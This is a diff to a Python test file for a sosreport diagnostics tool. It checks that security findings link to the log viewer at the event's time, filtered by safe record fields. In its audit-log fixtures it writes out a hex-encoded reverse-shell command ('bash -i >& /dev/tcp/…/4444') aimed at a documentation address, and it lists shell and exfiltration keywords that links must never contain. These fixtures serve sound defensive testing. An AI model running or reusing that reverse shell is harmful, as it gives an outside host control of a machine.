@@ -30,6 +30,13 @@ and a term the viewer's search matches (a bare record type).
     row counts in the planted mock. A row of W1, W2 and of L14's web server names - Read from and Logs - only the
     access logs its client was found in: no link opens a log without a line of the client.
  7. log_viewer.listed_name - what decides that - names exactly the files the viewer lists.
+ 8. A row that states a time lands on the event (THE BUG: A11's "Open logs" opened the whole audit log and the event
+    had to be hunted for): the link carries the window - from / to, to the second, the end exclusive, before the term -
+    on the clock the viewer's Timestamp column shows for that log (an audit epoch: the local time of the machine the
+    backend runs on, in any zone; a syslog or access-log line: its own clock), and a term that is a field of the
+    record (the program, the module, the record type, the address) - never the command line or an argument. A row of
+    several runs opens the last one, in the file that holds it, and its title says so. A row without a time keeps
+    the search alone.
 
 Needs the backend venv (the parsers import Flask's siblings); run-all.sh picks it up as a .test.py. Every name and
 address is made up.
@@ -40,7 +47,8 @@ import re
 import shutil
 import sys
 import tempfile
-from datetime import datetime
+import subprocess
+from datetime import datetime, timedelta, timezone
 from urllib.parse import unquote
 
 HERE = os.path.dirname(os.path.abspath(__file__))
@@ -49,13 +57,14 @@ sys.path.insert(0, os.path.join(REPO, "backend"))
 sys.path.insert(0, os.path.join(HERE, "fixtures", "diagnostics-mock"))
 
 import mock_sosreport  # noqa: E402
+import mock_sos_security  # noqa: E402
 from parsers.sosreport import _seccheck as sc  # noqa: E402
 from parsers.sosreport import log_viewer as lv  # noqa: E402
 from parsers.sosreport import sec_checks, sec_logins, sec_selinux, sec_web  # noqa: E402
 
 WORK = tempfile.mkdtemp(prefix="diag-sos-security-log-links-")
 results = []
-QUERY = re.compile(r"^sources=([^&]*)(?:&q=(.*))?$")
+QUERY = re.compile(r"^sources=([^&]*)((?:&(?:from|to)=[^&]*)*)(?:&q=(.*))?$")       # the viewer's own reading (diagnostics-ui.js QUERY): the window before the term
 AUDIT_CHECKS = ("A2", "A5", "A6", "A7", "A8", "A9", "A11", "A12", "A13", "A14", "A15")
 
 
@@ -70,7 +79,17 @@ def split(query):
     if not m:
         return None, False, None
     named = [s.strip() for s in unquote(m.group(1)).split(",") if s.strip()]
-    return [s for s in named if not s.startswith("else:")], named[-1:] == ["else:default"], unquote(m.group(2) or "")
+    return [s for s in named if not s.startswith("else:")], named[-1:] == ["else:default"], unquote(m.group(3) or "")
+
+
+def window(query):
+    """A link's window as the viewer takes it (setWindow): (from, the last second - To is inclusive, the link's end is
+    not), or None for a link without one."""
+    m = QUERY.match(query or "")
+    opt = dict(kv.split("=", 1) for kv in (m.group(2) if m else "").split("&") if kv)
+    if "from" not in opt or "to" not in opt:
+        return None
+    return datetime.fromisoformat(unquote(opt["from"])), datetime.fromisoformat(unquote(opt["to"])) - timedelta(seconds=1)
 
 
 def glob(name):
@@ -82,9 +101,10 @@ def matched(sources, listed):
     return [n for n in listed if any(glob(s).match(n) for s in sources)]
 
 
-def hits(root, paths, term):
-    """The number of entries of `paths` the viewer's filter keeps for `term`, and the number read."""
-    res = lv.parse_date_range(root, "2026-01-01", "2026-12-31", paths, limit=1000000)
+def hits(root, paths, term, win=None):
+    """The number of entries of `paths` the viewer's filter keeps for `term`, and the number read - of the whole log,
+    or of the window a link opens it at (window())."""
+    res = lv.parse_date_range(root, win[0].isoformat() if win else "2026-01-01", win[1].isoformat() if win else "2026-12-31", paths, limit=1000000)
     entries = res.get("log_entries") or []
     terms = [t.strip().lower() for t in term.split(",") if t.strip()]
     text = lambda e: f"{e.get('hostname', '')} {e.get('process', '')} {e.get('message', '')}".lower()   # noqa: E731
@@ -207,6 +227,33 @@ try:
           and type(lv.get_parser_for_file(os.path.join(rot, "var/log/audit/audit.log"))).__name__ == "AuditLogParser" and type(lv.get_parser_for_file(os.path.join(rot, "var/log/secure"))).__name__ == "JournalctlParser",
           parser.extract_date_range(acc))
 
+    # where the report lies says nothing about its logs: a parent folder (or a temporary directory's random name)
+    # that holds a word the parsers know - yum, dnf, nova, heat, rhsm, /containers/ - changes no log's parser
+    from parsers import reportfs  # noqa: E402
+    named = os.path.join(WORK, "yum-dnf-nova-heat-rhsm", "Containers", "sosreport-nova01-2026-10-13-abcdef")
+    shutil.copytree(planted, named, symlinks=True)
+    journal = "sos_commands/logs/journalctl_--no-pager"
+    kinds = {rel: type(lv.get_parser_for_file(os.path.join(named, rel))).__name__ for rel in (
+        "var/log/secure", "var/log/maillog", "var/log/messages", "var/log/httpd/access_log", "var/log/audit/audit.log", journal,
+        "var/log/dnf.log", "var/log/rhsm/rhsm.log", "var/log/containers/nova/nova-api.log", "var/log/example-app/app_1.log")}
+    plain = {rel: type(lv.get_parser_for_file(os.path.join(planted, rel))).__name__ for rel in kinds}
+    sec_named, sec_plain = os.path.join(named, "var/log/secure"), os.path.join(planted, "var/log/secure")
+    check("4. a report under folders named yum-dnf-nova-heat-rhsm/Containers, itself named after a host nova01: every log has the parser it has anywhere (the secure and mail logs and the journal the journal's, the access log its own, audit.log the audit parser's; dnf.log, rhsm.log and a nova log theirs - by their path inside the report), and the secure log's entries and date range are the same",
+          kinds == plain and kinds["var/log/secure"] == kinds["var/log/maillog"] == kinds["var/log/messages"] == kinds[journal] == kinds["var/log/example-app/app_1.log"] == "JournalctlParser"
+          and kinds["var/log/httpd/access_log"] == "AccessLogParser" and kinds["var/log/audit/audit.log"] == "AuditLogParser" and kinds["var/log/dnf.log"] == "DnfLogParser"
+          and kinds["var/log/rhsm/rhsm.log"] == "RhsmLogParser" and kinds["var/log/containers/nova/nova-api.log"] == "OpenStackLogParser"
+          and lv.extract_date_range(sec_named)[:2] == lv.extract_date_range(sec_plain)[:2] and lv.extract_date_range(sec_named)[0] is not None
+          and len(lv.get_parser_for_file(sec_named).parse_entries(sec_named, None, None)) == len(lv.get_parser_for_file(sec_plain).parse_entries(sec_plain, None, None)) > 0, kinds)
+    # a directory that is no sosreport (no sos_commands): inside a request's report (reportfs) the path counts from it
+    loose = os.path.join(WORK, "dnf-heat", "picked")
+    os.makedirs(os.path.join(loose, "logs", "dnf"))
+    with reportfs.report(loose):
+        scoped = (lv.path_in_report(os.path.join(loose, "logs", "app.log")), type(lv.get_parser_for_file(os.path.join(loose, "logs", "app.log"))).__name__,
+                  type(lv.get_parser_for_file(os.path.join(loose, "logs", "dnf", "app.log"))).__name__)
+    check("4. without sos_commands the path counts from the report the request entered; with no report at all it is taken as it is",
+          scoped == ("/logs/app.log", "JournalctlParser", "DnfLogParser") and lv.path_in_report("/nowhere/dnf/app.log") == "/nowhere/dnf/app.log"
+          and type(lv.get_parser_for_file("/nowhere/dnf/app.log")).__name__ == "DnfLogParser", scoped)
+
     print("5. an ENRICHED audit log")
     enriched = os.path.join(WORK, "enriched")
     shutil.copytree(planted, enriched, symlinks=True)
@@ -274,7 +321,7 @@ try:
     two_root, two_paths = sc.report_root(two), {log["name"]: log["path"] for log in lv.parse(two)["available_logs"]}
     w1_two = {i["name"]: i for r in sec_web.evaluate(two) if r["id"] == "W1" for i in r["items"]}
     l14_two = [i for r in sec_logins.evaluate(two) if r["id"] == "L14" for i in r["items"] if i["kind"] == "web server"]
-    links_two = lambda item: [(k["aria"], split(k["query"])[2], hits(two, [two_paths[split(k["query"])[0][0]]], split(k["query"])[2])[0]) for k in links_of(sc.open_logs(item, two_root))]   # noqa: E731
+    links_two = lambda item: [(k["aria"], split(k["query"])[2], hits(two, [two_paths[split(k["query"])[0][0]]], split(k["query"])[2], window(k["query"]))[0]) for k in links_of(sc.open_logs(item, two_root))]   # noqa: E731
     check("6. a client found in two access logs has two links, each filtered by its address and each with its lines (14 and 14), and Read from names the two; the third log of the scan, which it is not in, has none",
           sorted(w1_two) == ["198.51.100.81", "203.0.113.70"] and w1_two["203.0.113.70"]["where"] == "var/log/httpd/access_log, var/log/httpd/ssl_access_log"
           and links_two(w1_two["203.0.113.70"]) == [("Open logs: var/log/httpd/access_log", "203.0.113.70", 14), ("Open logs: var/log/httpd/ssl_access_log", "203.0.113.70", 14)]
@@ -290,8 +337,8 @@ try:
     check("6. the filter is What's term: A6 the address ('40 failed authentications from 203.0.113.99'), A2 and A5 the program ('(the program httpd)'), A7 and A8 the record's login uid ('by the login uid 990' -> auid=990), L14 the service ('40 failed logins to postfix')",
           term_of("A6") == ["203.0.113.99"] and term_of("A2") == ["httpd"] and "example-cgi" in term_of("A5") and term_of("A7") == ["auid=990"] and term_of("A8") == ["auid=990"]
           and [t for t in term_of("L14") if t != "203.0.113.34"] == ["cockpit", "dovecot", "postfix", "vsftpd"], {c: term_of(c) for c in ("A6", "A2", "A5", "A7", "A8", "L14")})
-    plain = ("L2", "L3", "L9", "A9", "A11", "A12", "A13", "A14", "A15")
-    check("6. no filter where neither What nor Name names a term - What a count, a time, a judgement; Name 'root from 203.0.113.99' (L2, L3, L9), a path (A9, A13), a command (A11), a module (A12), a rule key (A14), a record type (A15): the link has no &q=",
+    plain = ("L9", "A14")
+    check("6. no filter where neither What nor Name names a term and the check names none - What a count; Name 'root from 203.0.113.99' (L9), a rule key (A14): the link has no &q= (the rows that state a time name their own term: section 8)",
           all(term_of(cid) == [""] for cid in plain) and all("&q=" not in k["query"] for cid, _i, ls in linked if cid in plain for k in ls), {c: term_of(c) for c in plain if term_of(c) != [""]})
 
     # Name's term, where What names none
@@ -312,7 +359,7 @@ try:
           and q_of(it("svcuser", "3 records (the program sshd)", "Account")) == ["sshd"] and q_of(it("203.0.113.99", "240 failed logins", "Address")) == ["203.0.113.99"] and q_of(it("deploy", "33 failed logins from 9 addresses", "Account")) == ["deploy"]
           and q_of(it("deploy", "failed from 203.0.113.9 and 198.51.100.4", "Account")) == ["deploy"] and q_of(it("root from 203.0.113.99", "logged in (password) at Oct 12 03:05:02", "Login")) == [""]
           and "&q=" not in cells(it("several accounts", "33 failed logins", "Account"))[0]["query"], q_of(it("deploy", "33 failed logins from 9 addresses", "Account")))
-    named = {cid: sorted({(i["kind"], i["name"], split(k["query"])[2]) for i in by_id[cid]["items"] for k in cells(i) if not sc.log_term(i["what"])}) for cid in with_logs}
+    named = {cid: sorted({(i["kind"], i["name"], split(k["query"])[2]) for i in by_id[cid]["items"] for k in cells(i) if not sc.log_term(i["what"]) and "term" not in i}) for cid in with_logs}
     named = {cid: rows for cid, rows in named.items() if any(term for _k, _n, term in rows)}
     check("6. the mock, the checks filtered by Name: an address in L1, L12, W1, W2 and L14's web row; an account in L6, L10, L11 - each row's term is its Name, to the letter",
           sorted(named) == ["L1", "L10", "L11", "L12", "L14", "L6", "W1", "W2"] and all(term in ("", name) for rows in named.values() for _k, name, term in rows)
@@ -333,7 +380,7 @@ try:
             # the lines the row counts: the secure log's groupadd line of this group, the audit log's group records of this group (grp= first, else acct=)
             counted_lines = ([line for line in raw if re.search(r"groupadd\[\d+\]: new group: name=" + re.escape(i["name"]) + r"\b", line)] if src[0] == "secure"
                              else [line for line in raw if re.match(r"type=(?:ADD_GROUP|DEL_GROUP|GRP_MGMT) ", line) and re.search(r'\b(?:grp|acct)="?' + re.escape(i["name"]) + r'"?(?:\s|$|\')', line)])
-            groups.append((i["name"], src[0], term, len(counted_lines), sum(1 for line in counted_lines if term in line), hits(planted, [paths[src[0]]], term)[0]))
+            groups.append((i["name"], src[0], term, len(counted_lines), sum(1 for line in counted_lines if term in line), hits(planted, [paths[src[0]]], term, window(k["query"]))[0]))
     check("6. L6's group rows on the mock: in each log a row links to, the group's own lines are there (the groupadd line of the secure log, the group records of the audit log), every one of them holds the name, and the filtered view shows at least as many",
           sorted({(n, s_) for n, s_, *_x in groups}) == [("backup", "audit/audit.log"), ("backup", "secure"), ("olduser", "audit/audit.log")] and all(term == name and own > 0 and held == own and shown >= own for name, _s, term, own, held, shown in groups), groups)
     check("6. What's term stays where What has one, whatever Name is: A6 the address (Name the account svcuser), L14's services (Name the client's address), A2 and A5 the program, A7 and A8 the login uid",
@@ -348,9 +395,9 @@ try:
         m = re.match(r"^([\d,]+) (?:denials?|records?|failed authentications|failed logins|requests?)\b", i["what"])
         want = int(m.group(1).replace(",", "")) if m else 1
         if not sc.log_term(i["what"]):          # Name's term, or none: the lines of every log the row was read from, together
-            found = [(split(k["query"])[0][0], split(k["query"])[2]) for k in ls]
-            if any(term for _s, term in found):
-                per = [(src, hits(planted, [paths[src]], term)[0]) for src, term in found]
+            found = [(split(k["query"])[0][0], split(k["query"])[2], window(k["query"])) for k in ls]
+            if any(term for _s, term, _w in found) and "term" not in i:
+                per = [(src, hits(planted, [paths[src]], term, win)[0]) for src, term, win in found]
                 by_name.append((cid, i["name"], sum(n for _s, n in per), want))
                 for src, n in per:
                     if not n:
@@ -360,7 +407,7 @@ try:
         for k in ls:
             src, _e, term = split(k["query"])
             if cid != "L14":
-                n, _all = hits(planted, [paths[src[0]]], term)
+                n, _all = hits(planted, [paths[src[0]]], term, window(k["query"]))
                 counted.append((cid, term, n, want))
             else:           # a line of a service may stand for several failures ("3 attempts", "2 more authentication failures"): every failure line of the item's address holds the service
                 with open(paths[src[0]], errors="replace") as f:
@@ -416,6 +463,133 @@ try:
     check("7. a report without var/log/secure: L1 was read from the journal, and its link opens the journal ('journalctl (system)'), named 'Open logs: sos_commands/logs/journalctl_--no-pager'",
           l1 and l1[0]["where"].startswith("sos_commands/logs/journalctl_--no-pager") and k and split(k[0]["query"])[0] == ["journalctl (system)"] and k[0]["aria"] == "Open logs: sos_commands/logs/journalctl_--no-pager", (l1, k))
     check("7. without the report's root there is no link (nothing says the viewer lists the file)", sc.open_logs(by_id["L1"]["items"][0], None) == "" and "Logs" not in [h["text"] for h in sc.as_object(by_id["L1"])["_detail"]["tables"][0]["head"]])
+
+    print("8. a row that states a time opens the log at that time")
+    T = datetime(2026, 10, 12, 3, 18, 30)
+    check("8. sc.at: the second of one time, or first through last (either order); the end is exclusive; no time, no window; the title names the last second, not the end",
+          sc.at(T) == {"from": "2026-10-12T03:18:30", "to": "2026-10-12T03:18:31", "note": ""} and sc.at(T.replace(microsecond=250000))["from"] == "2026-10-12T03:18:30"
+          and sc.at(T + timedelta(minutes=2), T)["from"] == "2026-10-12T03:18:30" and sc.at(T, T + timedelta(minutes=2))["to"] == "2026-10-12T03:20:31" and sc.at(None) is None
+          and sc.at_text(sc.at(T)) == "the second 2026-10-12 03:18:30" and sc.at_text(sc.at(T, T + timedelta(seconds=59))) == "2026-10-12 03:18:30 to 03:19:29"
+          and sc.at_text(sc.at(T, T + timedelta(days=1), note="the last of 3 runs")) == "2026-10-12 03:18:30 to 2026-10-13 03:18:30 (the last of 3 runs)")
+    q = sc.log_query(["audit/audit.log"], "bash", sc.at(T))
+    check("8. log_query: the window goes before the term, as the viewer reads a link (sources, from, to, q); log_link's title names the log, the term and the window",
+          q == "sources=audit%2Faudit.log%2Celse%3Adefault&from=2026-10-12T03:18:30&to=2026-10-12T03:18:31&q=bash" and split(q) == (["audit/audit.log"], True, "bash") and window(q) == (T, T)
+          and window(sc.log_query(["secure"], "x")) is None
+          and sc.log_link("Open logs", ["secure"], "apache", "var/log/secure", window=sc.at(T))["link"]["title"] == "Log Collection > Log Viewer: var/log/secure, searched for apache, the second 2026-10-12 03:18:30", q)
+    check("8. safe_term: plain words of the record's own fields, joined as any-of; a word with a space, a comma or a quote, one letter, or a long one is left out - a command line can never be a term",
+          sc.safe_term("bash") == "bash" and sc.safe_term("example_hide", "insmod") == "example_hide,insmod" and sc.safe_term("/usr/bin/date", "TIME_") == "/usr/bin/date,TIME_" and sc.safe_term("sh") == "sh"
+          and sc.safe_term("bash -c x") == "" and sc.safe_term("a,b") == "" and sc.safe_term('a"b', "?") == "" and sc.safe_term("x" * 81) == "" and sc.safe_term("a module the record does not name", "modprobe") == "modprobe"
+          and sc.safe_term("", None) == "" and sc.safe_term("bash", "bash") == "bash")
+    check("8. the clocks: an audit epoch as the viewer shows it (this machine's local time); an access log's time as written, its offset dropped, to the second or the minute; a syslog stamp with the year of the report's `date`",
+          sc.audit_clock(1791774300) == datetime.fromtimestamp(1791774300) and sc.audit_clock(0) is None and sc.audit_clock("x") is None
+          and sc.access_clock("12/Oct/2026:03:10:07 +0200") == datetime(2026, 10, 12, 3, 10, 7) and sc.access_clock("12/Oct/2026:03:10") == datetime(2026, 10, 12, 3, 10) and sc.access_clock("12/Oct/2026:03:10:07.123") == datetime(2026, 10, 12, 3, 10, 7)
+          and sc.access_clock("yesterday") is None and sc.syslog_clock(sc.Report(planted))("Oct 12 03:05:02") == datetime(2026, 10, 12, 3, 5, 2) and sc.syslog_clock(sc.Report(planted))("not a time") is None
+          and sc.syslog_clock(sc.Report(planted))("") is None)
+    check("8. window_of: an item's own window, or - for an item of two logs with two clocks - the audit log's for the audit log and the other for the rest; item() keeps at and term only when given",
+          sc.window_of({"at": sc.at(T)}, "var/log/secure") == sc.at(T) and sc.window_of({"at": {"log": sc.at(T), "audit": None}}, "var/log/audit/audit.log") is None
+          and sc.window_of({"at": {"log": sc.at(T), "audit": sc.at(T, T + timedelta(seconds=5))}}, "var/log/audit/audit.log.1")["to"] == "2026-10-12T03:18:36"
+          and sc.window_of({"at": {"log": sc.at(T), "audit": None}}, "var/log/secure-20261005") == sc.at(T) and sc.window_of({}, "var/log/secure") is None
+          and "at" not in sc.item("x") and "term" not in sc.item("x") and sc.item("x", term="")["term"] == "" and sc.item("x", at=sc.at(T))["at"]["from"] == "2026-10-12T03:18:30")
+
+    # A11, the reported row: bash through /dev/tcp
+    ep = mock_sos_security.AUDIT_EPOCH
+    a11 = {(i["name"], i["kind"], i["what"].split(";")[0]): i for i in by_id["A11"]["items"]}
+    bash = a11[("bash", "Command", "opens a network connection through /dev/tcp")]
+    k = cells(bash)
+    local = datetime.fromtimestamp(ep + 810)
+    check("8. A11's bash row: one link, to the audit log, the window the event's second on the viewer's clock (the epoch as this machine's local time - not the UTC the row's words say), searched for the program",
+          len(k) == 1 and split(k[0]["query"]) == (["audit/audit.log"], True, "bash") and window(k[0]["query"]) == (local, local) and "2026-10-12 03:18:30 UTC" in bash["what"]
+          and k[0]["title"] == f"Log Collection > Log Viewer: var/log/audit/audit.log, searched for bash, the second {local:%Y-%m-%d %H:%M:%S} (audit times as the Log Viewer shows them: this machine's local time)", (k, bash["what"]))
+    audit_file = [paths["audit/audit.log"]]
+    in_window = lv.parse_date_range(planted, local.isoformat(), local.isoformat(), audit_file, limit=1000000)["log_entries"]
+    kinds_in = sorted(e["message"].split("]")[0][1:] for e in in_window)
+    check("8. ... the window holds the event's records and nothing else of the log (SYSCALL and its two EXECVE records, of 100s of lines; the commands 10 seconds before and after are outside), and the term finds the event there",
+          kinds_in == ["EXECVE", "EXECVE", "SYSCALL"] and all(e["timestamp_obj"][:19] == local.isoformat() for e in in_window) and hits(planted, audit_file, "bash", window(k[0]["query"]))[0] == 2
+          and hits(planted, audit_file, "")[1] > 100, (kinds_in, hits(planted, audit_file, "")[1]))
+    secrets = (mock_sos_security.PLANTED_SECRET, mock_sos_security.C2, "/dev/tcp", "base64", "curl", "--token", "x.sh", "4444")
+    a11_links = [k for i in by_id["A11"]["items"] for k in cells(i)]
+    check("8. no link of A11 holds a command line or an argument - the query and the title name the program, the window and the file only (the planted secret, the peer's address, /dev/tcp, an option: none of them)",
+          len(a11_links) == 4 and not [(w, k["query"]) for k in a11_links for w in secrets if w in unquote(k["query"]) or w in k["title"] or w in k["aria"]]
+          and sorted(split(k["query"])[2] for k in a11_links) == ["agent.py", "bash", "sh", "sh"], [(unquote(k["query"]), k["title"]) for k in a11_links])
+    every_link = [(cid, i, k) for cid, i, ls in linked for k in ls]
+    check("8. no link of any check holds the planted secret",
+          not [(cid, k["query"]) for cid, _i, k in every_link if mock_sos_security.PLANTED_SECRET in unquote(k["query"]) + k["title"]])
+    timed = sorted({cid for cid, _i, k in every_link if window(k["query"])}, key=lambda c: (c[0], int(c[1:])))
+    check("8. the checks whose rows state a time open the log at it: A7, A8, A9, A11, A12, A13, A15, L2, L3, L6, L10, L14 (its web row), W1, W2; the rows that are a count over the whole log keep the search alone (A2, A5, A6, A14, L1, L9, L11, L12, L14's services)",
+          timed == ["A7", "A8", "A9", "A11", "A12", "A13", "A15", "L2", "L3", "L6", "L10", "L14", "W1", "W2"]
+          and not [cid for cid, i, k in every_link if cid in ("A2", "A5", "A6", "A14", "L1", "L9", "L11", "L12") and window(k["query"])]
+          and [i["kind"] for cid, i, k in every_link if cid == "L14" and window(k["query"])] == ["web server"], timed)
+    landed = [(cid, i["name"], split(k["query"])[0][0], split(k["query"])[2]) + hits(planted, [paths[split(k["query"])[0][0]]], split(k["query"])[2], window(k["query"])) for cid, i, k in every_link if window(k["query"])]
+    whole = {src: hits(planted, [paths[src]], "")[1] for src in {x[2] for x in landed}}
+    check("8. every such link lands: its window with its term shows rows (never an empty view), and the window alone is a small part of its log (at most a tenth of the lines: the event's surroundings, not the log)",
+          len(landed) >= 30 and all(n > 0 and 0 < total <= max(3, whole[src] // 10) for _c, _n, src, _t, n, total in landed if _c not in ("W1", "W2", "L14", "A9"))
+          and all(n > 0 and total < whole[src] for _c, _n, src, _t, n, total in landed), [(x, whole[x[2]]) for x in landed if not x[4] or x[5] >= whole[x[2]]])
+    want_rows = {"A12": [("example_hide", "example_hide,insmod", 2), ("br_netfilter", "br_netfilter,modprobe", 2)], "A13": [("/usr/bin/date", "/usr/bin/date,TIME_", 2)], "A15": [("DAEMON_END", "DAEMON_END", 1), ("DAEMON_ABORT", "DAEMON_ABORT", 1)]}
+    got_rows = {cid: [(name, term, n) for c, name, _s, term, n, _t in landed if c == cid] for cid in want_rows}
+    check("8. the terms are fields of the records: A12 the module or the program that loaded it (KERN_MODULE and SYSCALL of the event), A13 the program or a TIME_ record, A15 the record type - each finds its event's records in the window, to the row",
+          got_rows == want_rows, got_rows)
+    l2 = [(i["name"], split(k["query"])[2], window(k["query"])[0], hits(planted, [paths["secure"]], split(k["query"])[2], window(k["query"]))) for cid, i, k in every_link if cid in ("L2", "L3")]
+    check("8. L2 and L3 (Name 'root from <address>'): the secure log at the second of the login as the line writes it (03:05:02, no zone), searched for the address - the Accepted line is there",
+          ("root from 203.0.113.99", "203.0.113.99", datetime(2026, 10, 12, 3, 5, 2)) in [x[:3] for x in l2] and all(n >= 1 and total <= 5 for *_x, (n, total) in l2) and len(l2) == 3, l2)
+    toor = [(k["aria"], window(k["query"])) for i in by_id["L6"]["items"] if i["name"] == "toor" for k in cells(i)]
+    check("8. L6, a row of two logs: each link has its own log's time - the secure log the line's (03:04:09), the audit log its records' on the viewer's clock (the epoch as local time)",
+          toor == [("Open logs: var/log/secure", (datetime(2026, 10, 12, 3, 4, 9),) * 2), ("Open logs: var/log/audit/audit.log", (datetime.fromtimestamp(ep - 51),) * 2)], toor)
+    w = {(cid, i["name"]): window(k["query"]) for cid, i, k in every_link if cid in ("W1", "W2")}
+    check("8. W1 from the client's first request through its last, W2 and L14's web row from the first minute of the burst through the whole last minute; a row read from an HAProxy log has no window (the viewer lists it by syslog's time, not the request's)",
+          w[("W1", "203.0.113.50")] == (datetime(2026, 10, 12, 3, 9, 0), datetime(2026, 10, 12, 3, 9, 53)) and w[("W2", "203.0.113.50")] == (datetime(2026, 10, 12, 3, 11, 0), datetime(2026, 10, 12, 3, 12, 59))
+          and sec_web.row_window({"first": "12/Oct/2026:03:10", "last": "12/Oct/2026:03:10", "files": ["var/log/haproxy.log"]}, ["var/log/haproxy.log"], ["var/log/haproxy.log"], minutes=True) is None
+          and sec_web.row_window({"first": "12/Oct/2026:03:10", "last": "12/Oct/2026:03:10", "files": ["a"]}, ["a"], [], minutes=True) == sc.at(datetime(2026, 10, 12, 3, 10), datetime(2026, 10, 12, 3, 10, 59))
+          and sec_web.row_window({"first": "?", "last": "?", "files": ["a"]}, ["a"], []) is None, w)
+
+    # several runs over a rotation: the last run, in the file that holds it
+    runs = os.path.join(WORK, "runs")
+    ev = lambda epoch, serial, exe="/usr/bin/bash": [   # noqa: E731
+        f'type=SYSCALL msg=audit({epoch}.100:{serial}): arch=c000003e syscall=59 success=yes exit=0 a0=1 a1=2 a2=3 a3=4 items=2 ppid=1 pid={serial} auid=4294967295 uid=48 gid=48 euid=48 suid=48 fsuid=48 egid=48 sgid=48 fsgid=48 tty=(none) ses=4294967295 comm="bash" exe="{exe}" key="exec"',
+        f'type=EXECVE msg=audit({epoch}.100:{serial}): argc=3 a0="bash" a1="-c" a2={"bash -i >& /dev/tcp/203.0.113.66/4444 0>&1".encode().hex().upper()}']
+    quiet_line = lambda epoch, serial: f'type=SYSCALL msg=audit({epoch}.100:{serial}): arch=c000003e syscall=59 success=yes exit=0 a0=1 a1=2 a2=3 a3=4 items=2 ppid=1 pid={serial} auid=1000 uid=1000 gid=1000 euid=1000 suid=1000 fsuid=1000 egid=1000 sgid=1000 fsgid=1000 tty=pts0 ses=3 comm="ls" exe="/usr/bin/ls" key="exec"'   # noqa: E731
+    for rel, body in (("version.txt", "sosreport: 4.7.0\n"), ("sos_commands/date/date", "Mon Oct 12 14:00:00 UTC 2026\n"),
+                      ("var/log/audit/audit.log.1", "\n".join(ev(ep - 5000, 501) + [quiet_line(ep - 4999, 502)] + ev(ep - 4000, 503)) + "\n"),
+                      ("var/log/audit/audit.log", "\n".join([quiet_line(ep - 100, 601)] + ev(ep, 602) + [quiet_line(ep, 603), quiet_line(ep + 1, 604), quiet_line(ep + 60, 605)]) + "\n")):
+        os.makedirs(os.path.dirname(os.path.join(runs, rel)), exist_ok=True)
+        with open(os.path.join(runs, rel), "w") as f:
+            f.write(body)
+    runs_paths = {log["name"]: log["path"] for log in lv.parse(runs)["available_logs"]}
+    row = [i for r in sec_selinux.evaluate(runs) if r["id"] == "A11" for i in r["items"]]
+    rk = links_of(sc.open_logs(row[0], sc.report_root(runs))) if row else []
+    last = datetime.fromtimestamp(ep)
+    shown = lv.parse_date_range(runs, last.isoformat(), last.isoformat(), [runs_paths["audit/audit.log"]], limit=1000)["log_entries"] if rk else []
+    check("8. a row of several runs (run 3 times, over audit.log.1 and audit.log): one link, to the file of the last run, at the last run's second - the title says 'the last of 3 runs'; Read from still names both files",
+          len(row) == 1 and "run 3 times" in row[0]["what"] and row[0]["where"] == "var/log/audit/audit.log.1, var/log/audit/audit.log" and len(rk) == 1 and split(rk[0]["query"]) == (["audit/audit.log"], True, "bash")
+          and window(rk[0]["query"]) == (last, last) and "(the last of 3 runs; audit times as the Log Viewer shows them: this machine's local time)" in rk[0]["title"] and rk[0]["aria"] == "Open logs: var/log/audit/audit.log", (row, rk))
+    check("8. ... the window shows the last run's two records and the one other record of that second - not the run a second later, not the earlier runs; the term keeps the run's two",
+          sorted(e["pid"] for e in shown) == ["", "602", "603"] and hits(runs, [runs_paths["audit/audit.log"]], "bash", (last, last))[0] == 2, [(e["pid"], e["message"][:20]) for e in shown])
+
+    # the zone of the machine the backend runs on: the window moves with the viewer's clock, the event stays in it
+    probe = (
+        "import os, sys, json, time\n"
+        "sys.path.insert(0, sys.argv[1])\n"
+        "from datetime import datetime, timedelta\n"
+        "from urllib.parse import unquote\n"
+        "import re, io, contextlib\n"
+        "from parsers.sosreport import _seccheck as sc, log_viewer as lv, sec_selinux\n"
+        "with contextlib.redirect_stdout(io.StringIO()):\n"
+        "    row = [i for r in sec_selinux.evaluate(sys.argv[2]) if r['id'] == 'A11' for i in r['items']][0]\n"
+        "    cell = sc.open_logs(row, sc.report_root(sys.argv[2]))\n"
+        "    q = unquote(cell['link']['query'])\n"
+        "    a, b = re.search(r'&from=([^&]*)&to=([^&]*)', q).groups()\n"
+        "    end = (datetime.fromisoformat(b) - timedelta(seconds=1)).isoformat()\n"
+        "    path = [l['path'] for l in lv.parse(sys.argv[2])['available_logs'] if l['name'] == 'audit/audit.log']\n"
+        "    rows = lv.parse_date_range(sys.argv[2], a, end, path, limit=1000)['log_entries']\n"
+        "print(json.dumps({'from': a, 'what': row['what'], 'rows': sorted(e['pid'] for e in rows), 'shown': sorted({e['timestamp_obj'][:19] for e in rows})}))\n")
+    zones = {}
+    for zone in ("UTC", "Asia/Tokyo", "America/New_York"):
+        out = subprocess.run([sys.executable, "-c", probe, os.path.join(REPO, "backend"), runs], env=dict(os.environ, TZ=zone), capture_output=True, text=True, timeout=120)
+        zones[zone] = json.loads(out.stdout.strip().splitlines()[-1]) if out.returncode == 0 and out.stdout.strip() else {"error": out.stderr[-600:]}
+    utc = datetime.fromtimestamp(ep, timezone.utc).replace(tzinfo=None)
+    want_from = {"UTC": utc, "Asia/Tokyo": utc + timedelta(hours=9), "America/New_York": utc - timedelta(hours=4)}
+    check("8. with the backend in UTC, in Tokyo (+9) and in New York (-4): the row's words say the same UTC time, the window is that instant on the viewer's clock of that machine, the Timestamp column shows the window's second, and the event's rows are in it - a UTC time on the finding never shifts the window",
+          all("error" not in z for z in zones.values()) and all(z["from"] == want_from[name].isoformat() and z["shown"] == [z["from"]] and z["rows"] == ["", "602", "603"] and f"{utc:%Y-%m-%d %H:%M:%S} UTC" in z["what"] for name, z in zones.items())
+          and len({z["from"] for z in zones.values()}) == 3, zones)
 finally:
     shutil.rmtree(WORK, ignore_errors=True)
 
